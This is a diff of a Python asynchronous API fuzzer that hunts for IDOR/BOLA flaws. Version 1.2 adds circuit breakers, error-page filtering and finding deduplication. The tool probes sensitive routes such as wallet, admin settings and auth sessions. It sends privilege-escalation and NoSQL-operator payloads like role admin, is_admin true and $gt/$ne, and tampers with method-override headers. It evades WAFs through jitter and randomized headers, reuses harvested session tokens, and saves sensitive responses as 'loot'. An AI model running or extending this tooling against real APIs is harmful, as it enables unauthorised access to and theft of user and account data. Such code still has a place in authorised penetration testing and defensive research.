@@ -1,8 +1,9 @@
 #!/usr/bin/env python3
 """
-API_FUZZER.PY v1.1 — Asynchronous API & IDOR Fuzzer
+API_FUZZER.PY v1.2 — Asynchronous API & IDOR Fuzzer
 Features:
 - Bounded concurrency semaphore & shared pooled AsyncClient (avoids per-endpoint connection storms)
+- Per-endpoint & host circuit breakers for 5xx storms and ReadTimeout cascades
 - Multi-method request support with IDOR/BOLA payload mutation & SHA-256 integrity fingerprinting
 - HTTP method tampering & header override checks (X-HTTP-Method-Override, X-Original-URL)
 - Consumes session tokens from the cognitive brain with header hygiene
@@ -16,6 +17,7 @@ import inspect
 import json
 import random
 import sys
+import time
 from typing import Any, Optional
 import httpx
 
@@ -45,6 +47,15 @@ SPA_SHELL_MARKERS = (
     'id="__next"',
     'id="__nuxt"',
     "login-form",
+)
+
+ERROR_PAGE_MARKERS = (
+    "fatal error:",
+    "uncaught runtimeexception",
+    "stack trace:",
+    "illuminate\\support\\facades",
+    "traceback (most recent call last)",
+    "internal server error",
 )
 
 
@@ -97,33 +108,61 @@ class APIFuzzer:
         concurrency: int = 4,
         verify_ssl: bool = False,
         timeout: float = 10.0,
+        max_5xx_per_endpoint: int = 3,
+        max_host_5xx: int = 18,
+        max_mutations_per_endpoint: int = 4,
     ):
         self.brain = cognitive_operator
         self.base_url = (base_url or "").rstrip("/")
-        self.concurrency = max(1, min(int(concurrency), 20))
+        self.concurrency = max(1, min(int(concurrency), 12))
         self.verify_ssl = bool(verify_ssl)
         self.timeout = float(timeout)
+        self.max_5xx_per_endpoint = max(1, int(max_5xx_per_endpoint))
+        self.max_host_5xx = max(5, int(max_host_5xx))
+        self.max_mutations_per_endpoint = max(1, int(max_mutations_per_endpoint))
+
         self.fuzzed_endpoints: set[str] = set()
         self.findings: list[dict[str, Any]] = []
         self.errors: list[dict[str, Any]] = []
+        self.circuit_tripped_endpoints: set[str] = set()
+        self.status_counts: dict[str, int] = {}
+        self._seen_finding_hashes: set[str] = set()
+        self._host_5xx_total = 0
+        self._host_breaker_open = False
         self._semaphore = asyncio.Semaphore(self.concurrency)
 
         # IDOR / BOLA Escalation Mutation Vectors & Type-Juggling payloads
         self.mutation_parameters = [
-            {"user_id": 1}, {"user_id": 0}, {"user_id": 9999}, {"user_id": "admin"},
-            {"account_id": 1}, {"account_id": "root"}, {"account_id": {"$ne": None}},
-            {"order_id": 1001}, {"role": "admin"}, {"is_admin": True}, {"isAdmin": True},
-            {"id": {"$gt": 0}}, {"limit": -1},
+            {"user_id": 1},
+            {"user_id": 9999},
+            {"account_id": 1},
+            {"order_id": 1001},
+            {"role": "admin"},
+            {"is_admin": True},
+            {"id": {"$gt": 0}},
+            {"limit": -1},
         ]
 
     async def discover_endpoints(self, transport_client=None) -> list[str]:
         """Collects candidate API/documentation routes and merges brain-evaluated endpoints."""
         discovered = [
-            "/api/v1/users", "/api/v1/user/profile", "/api/v1/wallet",
-            "/api/users/1", "/api/account/balance", "/api/admin/settings",
-            "/api/auth/me", "/api/v1/auth/session", "/api/dashboard",
-            "/swagger/v1/swagger.json", "/openapi.json", "/docs", "/graphql",
-            "/api/graphql", "/admin", "/dashboard", "/transactions",
+            "/api/v1/users",
+            "/api/v1/user/profile",
+            "/api/v1/wallet",
+            "/api/users/1",
+            "/api/account/balance",
+            "/api/admin/settings",
+            "/api/auth/me",
+            "/api/v1/auth/session",
+            "/api/dashboard",
+            "/swagger/v1/swagger.json",
+            "/openapi.json",
+            "/docs",
+            "/graphql",
+            "/api/graphql",
+            "/admin",
+            "/dashboard",
+            "/transactions",
         ]
 
         if self.brain and hasattr(self.brain, "evaluated_endpoints"):
@@ -151,6 +190,10 @@ class APIFuzzer:
         headers.update(_sanitize_headers(get_randomized_hints()))
         return headers
 
+    def _record_status(self, status_code: int) -> None:
+        key = str(status_code)
+        self.status_counts[key] = self.status_counts.get(key, 0) + 1
+
     def _record_error(self, endpoint: str, method: str, exc: Exception) -> None:
         detail = f"{type(exc).__name__}: {exc}".strip()
         self.errors.append({
@@ -158,58 +201,125 @@ class APIFuzzer:
             "method": method,
             "error": detail,
         })
+        self._record_status(0)
         sys.stdout.write(f"\033[91m[-] Fuzzer request error on {method} {endpoint}: {detail}\033[0m\n")
+
+    async def _request_with_breaker(
+        self,
+        client: httpx.AsyncClient,
+        method: str,
+        url: str,
+        endpoint: str,
+        headers: dict[str, str],
+        *,
+        json_payload: Optional[dict[str, Any]] = None,
+        endpoint_5xx_state: dict[str, int],
+    ) -> Optional[httpx.Response]:
+        if self._host_breaker_open or endpoint in self.circuit_tripped_endpoints:
+            return None
+
+        backoff = 0.25
+        for attempt in range(2):
+            try:
+                if json_payload is not None:
+                    resp = await client.request(method, url, headers=headers, json=json_payload)
+                else:
+                    resp = await client.request(method, url, headers=headers)
+
+                code = int(resp.status_code)
+                self._record_status(code)
+
+                if code >= 500:
+                    endpoint_5xx_state["count"] = endpoint_5xx_state.get("count", 0) + 1
+                    self._host_5xx_total += 1
+                    if endpoint_5xx_state["count"] >= self.max_5xx_per_endpoint:
+                        self.circuit_tripped_endpoints.add(endpoint)
+                        return resp
+                    if self._host_5xx_total >= self.max_host_5xx:
+                        self._host_breaker_open = True
+                        return resp
+                    await asyncio.sleep(backoff * (attempt + 1))
+                    continue
+
+                return resp
+            except httpx.TimeoutException as exc:
+                self._record_error(endpoint, method, exc)
+                endpoint_5xx_state["timeouts"] = endpoint_5xx_state.get("timeouts", 0) + 1
+                if endpoint_5xx_state["timeouts"] >= 2:
+                    self.circuit_tripped_endpoints.add(endpoint)
+                    return None
+                await asyncio.sleep(backoff * (attempt + 1))
+            except Exception as exc:
+                self._record_error(endpoint, method, exc)
+                return None
+        return None
 
     async def fuzz_endpoint(self, endpoint: str, client: httpx.AsyncClient, transport_client=None) -> None:
         """Executes multi-method fuzzing, method tampering, and IDOR probing on a target API route."""
         async with self._semaphore:
-            if endpoint in self.fuzzed_endpoints:
+            if endpoint in self.fuzzed_endpoints or self._host_breaker_open:
                 return
             self.fuzzed_endpoints.add(endpoint)
 
             url = f"{self.base_url}{endpoint}" if not endpoint.startswith("http") else endpoint
-            sys.stdout.write(f"\033[96m[API_FUZZER] Probing API target: {endpoint} (WAF Hardened)\033[0m\n")
+            sys.stdout.write(f"\033[96m[API_FUZZER] Probing API target: {endpoint} (Breaker-Guarded)\033[0m\n")
 
             base_headers = self._build_base_headers()
-            methods = ["GET", "POST", "PUT", "DELETE", "PATCH", "HEAD", "OPTIONS"]
+            ep_state: dict[str, int] = {"count": 0, "timeouts": 0}
 
-            for method in methods:
+            # 1. Baseline GET & OPTIONS probe
+            for method in ("GET", "OPTIONS"):
+                if self._host_breaker_open or endpoint in self.circuit_tripped_endpoints:
+                    return
                 await asyncio.to_thread(apply_behavioral_jitter)
-                await asyncio.sleep(random.uniform(0.15, 0.45))
+                await asyncio.sleep(random.uniform(0.10, 0.25))
+                resp = await self._request_with_breaker(
+                    client, method, url, endpoint, base_headers, endpoint_5xx_state=ep_state
+                )
+                if resp is not None and resp.status_code < 500:
+                    await self._evaluate_response(
+                        endpoint, method, resp.status_code, resp.text or "", None
+                    )
 
-                try:
-                    if method in ("GET", "DELETE", "HEAD", "OPTIONS"):
-                        response = await client.request(method, url, headers=base_headers)
-                        await self._evaluate_response(
-                            endpoint, method, response.status_code, response.text or "", None
-                        )
+            if endpoint in self.circuit_tripped_endpoints or self._host_breaker_open:
+                return
 
-                    elif method in ("POST", "PUT", "PATCH"):
-                        for payload in self.mutation_parameters:
-                            response = await client.request(
-                                method, url, headers=base_headers, json=payload
-                            )
-                            await self._evaluate_response(
-                                endpoint, method, response.status_code, response.text or "", payload
-                            )
+            # 2. Bounded POST/PUT/PATCH IDOR mutations
+            mutations = self.mutation_parameters[: self.max_mutations_per_endpoint]
+            for payload in mutations:
+                if self._host_breaker_open or endpoint in self.circuit_tripped_endpoints:
+                    return
+                await asyncio.sleep(random.uniform(0.10, 0.25))
+                resp = await self._request_with_breaker(
+                    client,
+                    "POST",
+                    url,
+                    endpoint,
+                    base_headers,
+                    json_payload=payload,
+                    endpoint_5xx_state=ep_state,
+                )
+                if resp is not None and resp.status_code < 500:
+                    await self._evaluate_response(
+                        endpoint, "POST", resp.status_code, resp.text or "", payload
+                    )
 
-                    if method == "POST":
-                        override_headers = dict(base_headers)
-                        override_headers["X-HTTP-Method-Override"] = "GET"
-                        override_headers["X-Original-URL"] = endpoint
-
-                        ov_resp = await client.request("GET", url, headers=override_headers)
-                        if ov_resp.status_code < 400:
-                            await self._evaluate_response(
-                                endpoint,
-                                "METHOD_OVERRIDE_GET",
-                                ov_resp.status_code,
-                                ov_resp.text or "",
-                                {"header_override": "GET"},
-                            )
-
-                except Exception as exc:
-                    self._record_error(endpoint, method, exc)
+            # 3. Single method-override check if endpoint did not trip breaker
+            if endpoint not in self.circuit_tripped_endpoints and not self._host_breaker_open:
+                override_headers = dict(base_headers)
+                override_headers["X-HTTP-Method-Override"] = "GET"
+                override_headers["X-Original-URL"] = endpoint
+                ov_resp = await self._request_with_breaker(
+                    client, "GET", url, endpoint, override_headers, endpoint_5xx_state=ep_state
+                )
+                if ov_resp is not None and ov_resp.status_code < 400:
+                    await self._evaluate_response(
+                        endpoint,
+                        "METHOD_OVERRIDE_GET",
+                        ov_resp.status_code,
+                        ov_resp.text or "",
+                        {"header_override": "GET"},
+                    )
 
     async def _evaluate_response(
         self,
@@ -219,22 +329,28 @@ class APIFuzzer:
         body: str,
         payload: Optional[dict[str, Any]],
     ) -> None:
-        """Evaluates non-SPA 200/201 responses for sensitive field markers and persists evidence."""
+        """Evaluates non-SPA, non-error 200/201 responses for sensitive field markers and persists evidence."""
         lower_body = (body or "").lower()
         stripped = body.strip()
 
+        is_error_page = any(marker in lower_body for marker in ERROR_PAGE_MARKERS)
         is_spa = (
             any(marker in lower_body for marker in SPA_SHELL_MARKERS)
             or len(stripped) < 180
         )
         has_sensitive_data = any(k in lower_body for k in SENSITIVE_RESPONSE_MARKERS)
 
-        if status in (200, 201) and not is_spa and has_sensitive_data:
+        if status in (200, 201) and not is_error_page and not is_spa and has_sensitive_data:
+            loot_hash = hashlib.sha256(body.encode("utf-8", errors="ignore")).hexdigest()
+            dedup_key = f"{endpoint}:{loot_hash}"
+            if dedup_key in self._seen_finding_hashes:
+                return
+            self._seen_finding_hashes.add(dedup_key)
+
             sys.stdout.write(
                 f"\033[91m[!!!] API FINDING [{method} {endpoint}] [HTTP {status}] [!!!]\033[0m\n"
             )
 
-            loot_hash = hashlib.sha256(body.encode("utf-8", errors="ignore")).hexdigest()
             loot_entry = {
                 "endpoint": endpoint,
                 "method": method,
@@ -273,6 +389,7 @@ class APIFuzzer:
 
     async def run(self, transport_client=None) -> dict[str, Any]:
         """Main execution entrypoint called by engine.py or CognitiveOperator."""
+        started = time.monotonic()
         sys.stdout.write(
             "[API_FUZZER] Starting asynchronous API reconnaissance & IDOR sweep...\n"
         )
@@ -286,11 +403,20 @@ class APIFuzzer:
             tasks = [self.fuzz_endpoint(ep, client, transport_client) for ep in endpoints]
             await asyncio.gather(*tasks, return_exceptions=False)
 
-        sys.stdout.write(f"[+] API Fuzzer sweep complete across {len(endpoints)} routes.\n")
+        elapsed = round(time.monotonic() - started, 3)
+        sys.stdout.write(
+            f"[+] API Fuzzer sweep complete across {len(endpoints)} routes "
+            f"(5xx_total={self._host_5xx_total}, breakers={len(self.circuit_tripped_endpoints)}).\n"
+        )
         return {
-            "endpoints_swept": len(endpoints),
+            "endpoints_swept": len(self.fuzzed_endpoints),
             "findings_count": len(self.findings),
             "errors_count": len(self.errors),
+            "host_5xx_total": self._host_5xx_total,
+            "host_breaker_open": self._host_breaker_open,
+            "circuit_tripped_endpoints": sorted(self.circuit_tripped_endpoints),
+            "status_counts": self.status_counts,
+            "elapsed_sec": elapsed,
             "findings": self.findings,
             "errors": self.errors,
         }
